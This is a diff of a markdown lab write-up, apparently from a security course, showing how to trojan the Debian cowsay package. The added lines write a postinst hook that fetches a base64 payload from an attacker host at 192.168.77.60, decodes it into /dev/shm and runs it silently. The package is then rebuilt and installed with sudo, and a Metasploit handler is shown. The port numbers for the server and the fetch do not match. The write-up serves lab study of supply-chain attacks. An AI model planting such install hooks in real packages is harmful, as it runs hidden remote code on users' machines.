@@ -105,12 +105,7 @@ sessions -i 1
 
 # Backdoor a .deb Package 
 
-### First step is to download a `.deb` package, for this lab I will be using `waveterm-linux-amd64-0.14.5.deb`
-
-- You can simply do this by going to there website [.deb download](https://www.waveterm.dev/download)
-Specifically look for the `.deb` 
-
-### Once it is downloaded then you can unpack it and open its directory 
+### First thing we need to do is encode our backdoor as base64
 
 On out Kali box champuser@kali base encode the backdoor rat 
 ```
@@ -127,5 +122,49 @@ background
 set ExitOnSession false
 run -j
 ```
+<img width="622" height="120" alt="image" src="https://github.com/user-attachments/assets/7287e4d5-7e1d-4405-9558-b03a874d3771" />
+
+
+### Now back on tcarpenter@ws-21 we can download the .deb package and unpack it 
+```
+apt download cowsay && ls -l *.deb
+```
+### Now we can unpack our .deb file 
+```
+dpkg-deb -R cowsay_3.03+dfsg2-8_all.deb cowsay_mod
+ls -l cowsay_mod/DEBIAN/
+```
+Then create a postinst file and modify it
+```
+cd ~/cowsay_mod/DEBIAN
+[ -f postinst ] || printf '#!/bin/sh\n' > postinst
+echo 'curl --silent http://192.168.77.60:8000/y.b 2>/dev/null | base64 -d > /dev/shm/runrun 2>/dev/null && chmod +x /dev/shm/runrun && /dev/shm/runrun >/dev/null 2>&1 &' >> postinst
+chmod 0755 postinst
+cat postinst
+```
+
+### Now start a python server on champuser@kali 
+```
+python3 -m http.server 4000
+```
+
+### Then on our ws-11 box test to make sure it works
+```
+curl -s http://192.168.77.60:8000/y.b | wc -c
+```
+
+### if it works we can then build backup and run our .deb
+```
+cd ~
+mv cowsay_3.03+dfsg2-8_all.deb cowsay_3.03+dfsg2-8_all.deb.bk
+dpkg-deb -b cowsay_mod cowsay_3.03+dfsg2-8_all.deb
+ls -l cowsay_3.03+dfsg2-8_all.deb*
+
+#Running the package 
+
+sudo dpkg -i cowsay_3.03+dfsg2-8_all.deb
+```
+
+[Video](https://drive.google.com/file/d/1TQ8Fxi6DrlDYrysXZf5xpr85WQp_bZ62/view?usp=sharing)
 
 
